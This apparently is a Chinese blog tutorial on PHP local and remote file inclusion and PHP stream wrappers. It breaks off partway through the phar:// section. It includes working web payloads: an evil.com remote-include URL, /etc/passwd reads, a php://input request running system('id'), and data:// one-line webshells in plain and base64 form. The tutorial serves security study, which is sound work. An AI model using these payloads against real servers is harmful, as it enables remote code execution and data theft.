@@ -1,0 +1,962 @@
+  <!DOCTYPE html>
+  <html lang="zh-CN"  data-theme-mode="auto">
+  <head>
+  <meta charset="utf-8">
+  
+  
+  
+  <script>window.REIMU_CONFIG = {};window.REIMU_CONFIG.icon_font = '4552607_ex15nbittbh';window.REIMU_CONFIG.clipboard_tips = {"success":{"zh-CN":"复制成功 (*^▽^*)"},"fail":{"zh-CN":"复制失败 (ﾟ⊿ﾟ)ﾂ"},"copyright":{"enable":false,"count":50,"license_type":"by-nc-sa"}};window.REIMU_CONFIG.clipboard_tips.copyright.content = '本博客所有文章除特别声明外，均采用 BY-NC-SA 许可协议。转载请注明出处！';window.REIMU_CONFIG.code_block = {"expand":true};window.REIMU_CONFIG.base = 'https://tong-rainbow.github.io';window.REIMU_CONFIG.relative = '/';window.REIMU_CONFIG.dark_mode = {"button":true,"mode":"auto"};</script>
+  <title>
+    文件包含漏洞 | Rainbow&#39;s Blog
+  </title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preload" as="style" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap"><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap" media="print" onload="this.media='all'">
+    <link rel="preload" href="//at.alicdn.com/t/c/font_4552607_ex15nbittbh.woff2" as="font" type="font/woff2" crossorigin="anonymous">
+    
+<link rel="stylesheet" href="/css/loader.css">
+
+    <meta name="description" content="文件包含漏洞文件包含概念在软件开发中，文件包含是一种代码复用技术，指程序在运行，通过特定语法将另一个文件的内容嵌入到当前文件中，从而直接使用该文件的代码、数据或资源、减少开发的代码。 文件包含漏洞文件包含漏洞（File Inclusion Vulnerability）是指应用程序中存在的一种安全漏洞，攻击者通过利用该漏洞可以在应用程序中执行任意代码。文件包含漏洞通常出现在动态网页中，攻击者通过在U">
+<meta property="og:type" content="article">
+<meta property="og:title" content="文件包含漏洞">
+<meta property="og:url" content="https://tong-rainbow.github.io/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/index.html">
+<meta property="og:site_name" content="Rainbow&#39;s Blog">
+<meta property="og:description" content="文件包含漏洞文件包含概念在软件开发中，文件包含是一种代码复用技术，指程序在运行，通过特定语法将另一个文件的内容嵌入到当前文件中，从而直接使用该文件的代码、数据或资源、减少开发的代码。 文件包含漏洞文件包含漏洞（File Inclusion Vulnerability）是指应用程序中存在的一种安全漏洞，攻击者通过利用该漏洞可以在应用程序中执行任意代码。文件包含漏洞通常出现在动态网页中，攻击者通过在U">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/74.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/75.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/76.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/77.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/78.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/79.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/80.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/81.png">
+<meta property="og:image" content="https://tong-rainbow.github.io/images/upload/82.png">
+<meta property="article:published_time" content="2026-11-25T10:08:49.000Z">
+<meta property="article:modified_time" content="2026-11-26T12:13:25.264Z">
+<meta property="article:author" content="tong-rainbow">
+<meta property="article:tag" content="文件包含">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://tong-rainbow.github.io/images/upload/74.png">
+    <link rel="alternate" href="/atom.xml" title="Rainbow's Blog" type="application/atom+xml">
+    <link rel="shortcut icon" href="/favicon.png">
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  <link rel="preload" as="style" onload="this.onload=null;this.rel='stylesheet'" href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+      
+<link rel="stylesheet" href="https://npm.webcache.cn/@waline/client@2.15.8/dist/waline.css" integrity="sha384-vltfZtesCdl6NYVcFVcjEaIi5RpNvZe9t7fXvq8twVtcoy+Ub9QgnxUYJmwOhYCK" crossorigin="anonymous">
+
+    
+<script src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js" integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script>
+
+    
+<link rel="stylesheet" href="https://npm.webcache.cn/@reimujs/aos@0.1.3/dist/aos.css" integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous">
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+  <body>
+      <div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate">
+          <svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+           M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg>
+      </div>
+      <div class="loading-word">少女祈祷中...</div>
+    </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script>
+<div id="copy-tooltip"></div>
+<div id="heatmap-tooltip"></div>
+
+
+    <div id="container">
+      <div id="wrap">
+        <div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation">
+        <a class="main-nav-link-wrap" href="/">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">首页</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/archives">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">归档</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/about">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">关于</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/friend">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">友链</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/message">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">留言板</span>
+        </a>
+    <a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation">
+      <a id="nav-rss-link" class="nav-icon" href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅" target="_blank"></a>
+  </nav>
+</div>
+<header id="header" aria-label="Site header">
+        <picture>
+        </picture>
+          <img  fetchpriority="high" src="/images/banner.webp" alt="文件包含漏洞">
+  <div id="header-outer">
+    <div id="header-title">
+          <span id="logo">
+            <h1 data-aos="slide-up">文件包含漏洞</h1>
+          </span>
+        <h2 id="subtitle-wrap" data-aos="slide-down">
+        </h2>
+    </div>
+  </div>
+</header>
+
+        <div id="content" aria-label="Page content"  class="sidebar-right" >
+          <aside id="sidebar" aria-label="Sidebar">
+  <div class="sidebar-wrapper-container sticky">
+  <div class="sidebar-wrapper">
+    <div class="sidebar-wrap" data-aos="fade-up">
+          <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E"><span class="toc-number">1.</span> <span class="toc-text">文件包含漏洞</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%A6%82%E5%BF%B5"><span class="toc-number">1.1.</span> <span class="toc-text">文件包含概念</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E-1"><span class="toc-number">1.2.</span> <span class="toc-text">文件包含漏洞</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E6%A0%B8%E5%BF%83%E5%87%BD%E6%95%B0%EF%BC%88PHP%EF%BC%89"><span class="toc-number">1.3.</span> <span class="toc-text">文件包含漏洞核心函数（PHP）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%88%86%E7%B1%BB%EF%BC%88%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%B8%B8%E4%B8%8E%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E7%9B%B8%E7%BB%93%E5%90%88%EF%BC%89"><span class="toc-number">1.4.</span> <span class="toc-text">文件包含漏洞分类（文件包含漏洞常与文件上传漏洞相结合）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%9C%AC%E5%9C%B0%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%EF%BC%88FLI%EF%BC%89"><span class="toc-number">1.4.1.</span> <span class="toc-text">本地文件包含漏洞（FLI）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%BF%9C%E7%A8%8B%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%EF%BC%88RFI%EF%BC%89"><span class="toc-number">1.4.2.</span> <span class="toc-text">远程文件包含漏洞（RFI）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PHP%E4%BC%AA%E5%8D%8F%E8%AE%AE"><span class="toc-number">1.5.</span> <span class="toc-text">PHP伪协议</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#PHP-%E4%BC%AA%E5%8D%8F%E8%AE%AE%E6%80%BB%E8%A7%88"><span class="toc-number">1.5.0.1.</span> <span class="toc-text">PHP 伪协议总览</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#php-filter%EF%BC%9A%E6%9C%80%E9%87%8D%E8%A6%81%E7%9A%84%E5%8D%8F%E8%AE%AE"><span class="toc-number">1.6.</span> <span class="toc-text">php:&#x2F;&#x2F;filter：最重要的协议</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#3-1-%E8%AF%AD%E6%B3%95"><span class="toc-number">1.6.1.</span> <span class="toc-text">3.1 语法</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#php-input"><span class="toc-number">1.7.</span> <span class="toc-text">php:&#x2F;&#x2F;input</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#4-1-%E7%9B%B4%E6%8E%A5-RCE"><span class="toc-number">1.7.1.</span> <span class="toc-text">4.1 直接 RCE</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#data"><span class="toc-number">1.8.</span> <span class="toc-text">data:&#x2F;&#x2F;</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#5-1-%E5%9F%BA%E6%9C%AC%E7%94%A8%E6%B3%95"><span class="toc-number">1.8.1.</span> <span class="toc-text">5.1 基本用法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%90%8E%E7%BC%80%E6%8B%BC%E6%8E%A5"><span class="toc-number">1.8.2.</span> <span class="toc-text">后缀拼接</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#phar"><span class="toc-number">1.9.</span> <span class="toc-text">phar:&#x2F;&#x2F;</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%97%A0%E9%9C%80%E8%A7%A3%E5%8E%8B%EF%BC%8C%E7%9B%B4%E6%8E%A5%E8%AF%BB%E5%8F%96%E5%8C%85%E5%86%85%E6%96%87%E4%BB%B6"><span class="toc-number">1.9.1.</span> <span class="toc-text">无需解压，直接读取包内文件</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AD%98%E5%82%A8%E5%85%83%E6%95%B0%E6%8D%AE%EF%BC%88Manifest%EF%BC%89"><span class="toc-number">1.9.2.</span> <span class="toc-text">存储元数据（Manifest）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#zip"><span class="toc-number">1.10.</span> <span class="toc-text">zip:&#x2F;&#x2F;</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#7-1-%E7%94%A8%E6%B3%95"><span class="toc-number">1.10.1.</span> <span class="toc-text">7.1 用法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-2-%E5%90%8E%E7%BC%80%E6%8B%BC%E6%8E%A5"><span class="toc-number">1.10.2.</span> <span class="toc-text">7.2 后缀拼接</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#file"><span class="toc-number">1.10.3.</span> <span class="toc-text">file:&#x2F;&#x2F;</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8B%93%E5%B1%95%EF%BC%9A"><span class="toc-number">1.11.</span> <span class="toc-text">拓展：</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#iconv-%E8%BF%87%E6%BB%A4%E9%93%BE%EF%BC%9A%E6%97%A0%E6%96%87%E4%BB%B6-RCE"><span class="toc-number">1.11.1.</span> <span class="toc-text">iconv 过滤链：无文件 RCE</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%F0%9F%92%A1-%E6%A0%B8%E5%BF%83%E7%89%B9%E6%80%A7%EF%BC%9A%E5%86%85%E5%AD%98%E4%B8%8E%E7%A3%81%E7%9B%98%E7%9A%84%E8%87%AA%E5%8A%A8%E5%88%87%E6%8D%A2"><span class="toc-number">1.11.2.</span> <span class="toc-text">💡 核心特性：内存与磁盘的自动切换</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E5%8C%85%E5%90%AB"><span class="toc-number">1.12.</span> <span class="toc-text">日志包含</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E5%8C%85%E5%90%AB-1"><span class="toc-number">1.12.1.</span> <span class="toc-text">日志包含</span></a></li></ol></li></ol></li></ol>
+</div>
+</div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/avatar/avatar.png" data-sizes="auto" alt="tong-rainbow" class="lazyload">
+  <div class="sidebar-author-name">tong-rainbow</div>
+  <div class="sidebar-description"></div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">10</div>
+  </div>
+  <div class="sidebar-state-category">
+    <div>分类</div>
+    <div class="sidebar-state-number">1</div>
+  </div>
+  <div class="sidebar-state-tag">
+    <div>标签</div>
+    <div class="sidebar-state-number">5</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/message" aria-label="留言板"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">留言板</div>
+      </div>
+</div>
+</div>
+          <div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div>
+    </div>
+  </div>
+  <div class="sidebar-widget">
+  </div>
+  </div>
+</aside>
+
+          <section id="main" aria-label="Main content"><article id="post-文件包含漏洞" class="h-entry article" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-inner" data-aos="fade-up">
+    <div class="article-meta">
+      <div class="article-date">
+  <span class="article-date-link icon-calendar" data-aos="zoom-in">
+    <time datetime="2026-11-25T10:08:49.000Z" itemprop="datePublished">2026-11-25</time>
+    <time style="display: none;" id="post-update-time">2026-11-26</time>
+  </span>
+</div>
+
+    </div>
+    
+    <div class="hr-line"></div>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+        <h1 id="文件包含漏洞"><a href="#文件包含漏洞" class="headerlink" title="文件包含漏洞"></a>文件包含漏洞</h1><h2 id="文件包含概念"><a href="#文件包含概念" class="headerlink" title="文件包含概念"></a>文件包含概念</h2><p>在软件开发中，文件包含是一种<strong>代码复用</strong>技术，指程序在运行，通过特定语法将另一个文件的内容嵌入到当前文件中，从而直接使用该文件的代码、数据或资源、减少开发的代码。</p>
+<h2 id="文件包含漏洞-1"><a href="#文件包含漏洞-1" class="headerlink" title="文件包含漏洞"></a>文件包含漏洞</h2><p>文件包含漏洞（File Inclusion Vulnerability）是指应用程序中存在的一种安全漏洞，攻击者通过利用该漏洞可以在应用程序中执行任意代码。文件包含漏洞通常出现在动态网页中，攻击者通过在URL中注入恶意代码，使应用程序将恶意代码作为正常代码执行。这种漏洞的危害性很大，攻击者可以利用该漏洞窃取敏感信息、篡改数据、控制服务器等。</p>
+<h2 id="文件包含漏洞核心函数（PHP）"><a href="#文件包含漏洞核心函数（PHP）" class="headerlink" title="文件包含漏洞核心函数（PHP）"></a>文件包含漏洞核心函数（PHP）</h2><ul>
+<li><p>include</p>
+<p>在包含过程中出错会报错，不影响执行后续语句</p>
+</li>
+<li><p>include_once</p>
+<p>仅包含一次</p>
+</li>
+<li><p>require</p>
+<p>在包含过程中出错，就会直接退出，不执行后续语句</p>
+</li>
+<li><p>require_once</p>
+<p>仅包含一次</p>
+</li>
+</ul>
+<h2 id="文件包含漏洞分类（文件包含漏洞常与文件上传漏洞相结合）"><a href="#文件包含漏洞分类（文件包含漏洞常与文件上传漏洞相结合）" class="headerlink" title="文件包含漏洞分类（文件包含漏洞常与文件上传漏洞相结合）"></a>文件包含漏洞分类（文件包含漏洞常与文件上传漏洞相结合）</h2><h3 id="本地文件包含漏洞（FLI）"><a href="#本地文件包含漏洞（FLI）" class="headerlink" title="本地文件包含漏洞（FLI）"></a>本地文件包含漏洞（FLI）</h3><p>本地文件包含漏洞是指攻击者通过文件路径操控，让应用加载服务器上的本地文件。攻击者常利用该漏洞来读取敏感文件（如&#x2F;etc&#x2F;passwd、config.php等）（也称任意文件读取漏洞），甚至执行任意文件。</p>
+<p>以下是我在本机上自己写来验证的简单本地文件包含漏洞（没有任何过滤，虽然简单，但是自己实操一下感觉印象更加深刻）</p>
+<p><img src="/images/upload/74.png" alt="image-20261126004735567"></p>
+<p><img src="/images/upload/75.png" alt="image-20261126004802239"></p>
+<p>Windows和Linux敏感文件的位置：</p>
+<p><img src="/images/upload/76.png" alt="image-20261126005717594"></p>
+<h3 id="远程文件包含漏洞（RFI）"><a href="#远程文件包含漏洞（RFI）" class="headerlink" title="远程文件包含漏洞（RFI）"></a>远程文件包含漏洞（RFI）</h3><p>远程文件包含漏洞是指攻击者通过URL参数将外部远程文件包含到服务器中。攻击者可以上传恶意脚本或Webshell，将远程文件包含到服务器上并执行，导致代码远程执行。</p>
+<p>从下图可以看出，存在远程文件包含漏洞（注意URL）</p>
+<p><img src="/images/upload/77.png" alt="image-20261126010317606"></p>
+<p>漏洞存在前提：</p>
+<ul>
+<li><strong><code>allow_url_fopen=On</code></strong><ul>
+<li><strong>说明</strong>：允许 PHP 将 URL（如 <code>http://</code> 或 <code>ftp://</code>）当作本地文件来处理。开启后，像 <code>file_get_contents()</code> 这样的函数就可以直接读取远程服务器上的文件。</li>
+</ul>
+</li>
+<li><strong><code>allow_url_include=On</code></strong><ul>
+<li><strong>说明</strong>：允许 <code>include</code>、<code>include_once</code>、<code>require</code>、<code>require_once</code> 等包含函数直接包含远程 URL 文件。（会实际执行远程URL返回的代码）</li>
+</ul>
+</li>
+</ul>
+<p><img src="/images/upload/78.png" alt="image-20261126005134885"></p>
+<h2 id="PHP伪协议"><a href="#PHP伪协议" class="headerlink" title="PHP伪协议"></a>PHP伪协议</h2><p><img src="/images/upload/79.png" alt="image-20261126010742135"></p>
+<h4 id="PHP-伪协议总览"><a href="#PHP-伪协议总览" class="headerlink" title="PHP 伪协议总览"></a>PHP 伪协议总览</h4><table>
+<thead>
+<tr>
+<th>协议</th>
+<th>典型写法</th>
+<th>包含时行为</th>
+<th>关键条件</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>php://filter</code></td>
+<td><code>php://filter/convert.base64-encode/resource=index.php</code></td>
+<td>过滤后的内容交给 PHP 解析</td>
+<td>本身通常不受 <code>allow_url_include</code> 限制；底层 resource 另算</td>
+</tr>
+<tr>
+<td><code>php://input</code></td>
+<td><code>php://input</code></td>
+<td>读取 POST 原始 body 并解析</td>
+<td><code>allow_url_include=On</code>；非 multipart</td>
+</tr>
+<tr>
+<td><code>data://</code></td>
+<td><code>data://text/plain;base64,...</code></td>
+<td>内联数据被当作 PHP 解析</td>
+<td><code>allow_url_include=On</code> 且 <code>allow_url_fopen=On</code></td>
+</tr>
+<tr>
+<td><code>phar://</code></td>
+<td><code>phar:///path/evil.phar/shell.php</code></td>
+<td>包含 phar 内文件；PHP 7 可触发 metadata 反序列化</td>
+<td>合法 phar；PHP 8 不再自动反序列化 metadata</td>
+</tr>
+<tr>
+<td><code>zip://</code></td>
+<td><code>zip:///path/a.zip%23shell.php</code></td>
+<td>包含 zip 内文件</td>
+<td>zip 扩展；<code>#</code> 要编码为 <code>%23</code></td>
+</tr>
+<tr>
+<td><code>compress.zlib://</code></td>
+<td><code>compress.zlib:///path/shell.gz</code></td>
+<td>解压后包含</td>
+<td>zlib 扩展</td>
+</tr>
+<tr>
+<td><code>compress.bzip2://</code></td>
+<td><code>compress.bzip2:///path/shell.bz2</code></td>
+<td>解压后包含</td>
+<td>bzip2 扩展</td>
+</tr>
+<tr>
+<td><code>file://</code></td>
+<td><code>file:///etc/passwd</code></td>
+<td>包含本地文件</td>
+<td>受 <code>open_basedir</code> 限制</td>
+</tr>
+<tr>
+<td><code>http://</code> &#x2F; <code>ftp://</code></td>
+<td><code>http://evil.com/shell.txt</code></td>
+<td>远程文件包含（RFI）</td>
+<td><code>allow_url_include=On</code> + <code>allow_url_fopen=On</code></td>
+</tr>
+<tr>
+<td><code>expect://</code></td>
+<td><code>expect://id</code></td>
+<td>执行命令</td>
+<td>需 expect 扩展，默认没有</td>
+</tr>
+<tr>
+<td><code>glob://</code></td>
+<td><code>glob:///var/www/*</code></td>
+<td>目录遍历</td>
+<td></td>
+</tr>
+</tbody></table>
+<h2 id="php-filter：最重要的协议"><a href="#php-filter：最重要的协议" class="headerlink" title="php://filter：最重要的协议"></a><code>php://filter</code>：最重要的协议</h2><h3 id="3-1-语法"><a href="#3-1-语法" class="headerlink" title="3.1 语法"></a>3.1 语法</h3><p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">php://filter/read=&lt;过滤器1&gt;|&lt;过滤器2&gt;/resource=&lt;目标流&gt;</span><br><span class="line">php://filter/write=&lt;过滤器1&gt;|&lt;过滤器2&gt;/resource=&lt;目标流&gt;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>read=</code>：读链；</li>
+<li><code>write=</code>：写链；</li>
+<li>不写 <code>read=</code>&#x2F;<code>write=</code>：同时作用于读写链；</li>
+<li><code>resource=</code> 必须放在最后；</li>
+<li>多个过滤器用 <code>|</code> 分隔。</li>
+</ul>
+<p>示例：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">php://filter/read=convert.base64-encode/resource=index.php</span><br><span class="line">php://filter/convert.base64-encode/resource=index.php</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/upload/80.png" alt="image-20261126180844837"></p>
+<p><img src="/images/upload/81.png" alt="image-20261126183303790"></p>
+<p><img src="/images/upload/82.png" alt="image-20261126183310100"></p>
+<h2 id="php-input"><a href="#php-input" class="headerlink" title="php://input"></a><code>php://input</code></h2><p><code>php://input</code> 是只读流，读取 HTTP 请求的原始 body。</p>
+<h3 id="4-1-直接-RCE"><a href="#4-1-直接-RCE" class="headerlink" title="4.1 直接 RCE"></a>4.1 直接 RCE</h3><p>条件：</p>
+<ul>
+<li><code>allow_url_include=On</code>；</li>
+<li><code>allow_url_fopen=On</code>（<code>allow_url_include</code> 依赖它）；</li>
+<li>POST 不是 <code>multipart/form-data</code>；</li>
+<li>代码没有在参数后拼接 <code>.php</code> 等后缀。</li>
+</ul>
+<p>请求：</p>
+<p>http</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">POST /?file=php://input HTTP/1.1</span><br><span class="line">Host: target</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line">&lt;?php system(&#x27;id&#x27;);?&gt;</span><br></pre></td></tr></table></figure>
+
+<h2 id="data"><a href="#data" class="headerlink" title="data://"></a><code>data://</code></h2><p><code>data://</code> 把内联数据当作流。</p>
+<h3 id="5-1-基本用法"><a href="#5-1-基本用法" class="headerlink" title="5.1 基本用法"></a>5.1 基本用法</h3><p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=data://text/plain,&lt;?php system($_GET[&#x27;c&#x27;]);?&gt;</span><br></pre></td></tr></table></figure>
+
+<p>实际发送时需要对空格、<code>&lt;</code>、<code>&gt;</code>、<code>?</code>、<code>&amp;</code> 等做 URL 编码。</p>
+<p>更稳妥的是 base64：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=data://text/plain;base64,PD89YCRfR0VUWzBdYDs/Pg==</span><br></pre></td></tr></table></figure>
+
+<p>解码后：</p>
+<p>php</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&lt;?=`$_GET[0]`;?&gt;</span><br></pre></td></tr></table></figure>
+
+<h3 id="后缀拼接"><a href="#后缀拼接" class="headerlink" title="后缀拼接"></a>后缀拼接</h3><p>如果代码自动补 <code>.php</code>，纯文本 data URI 可以这样：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">data://text/plain,&lt;?php system($_GET[&#x27;c&#x27;]);?&gt;.php</span><br></pre></td></tr></table></figure>
+
+<p><code>?&gt;</code> 后面的 <code>.php</code> 在 PHP 标签外，只会被输出，不影响代码执行。</p>
+<blockquote>
+<p>base64 形式在拼接 <code>.php</code> 后缀时，尾部非 base64 字符可能导致解码问题，实战优先纯文本或先确认目标行为。</p>
+</blockquote>
+<h2 id="phar"><a href="#phar" class="headerlink" title="phar://"></a><code>phar://</code></h2><p><code>phar://</code> 有两个完全不同的利用方向：</p>
+<ol>
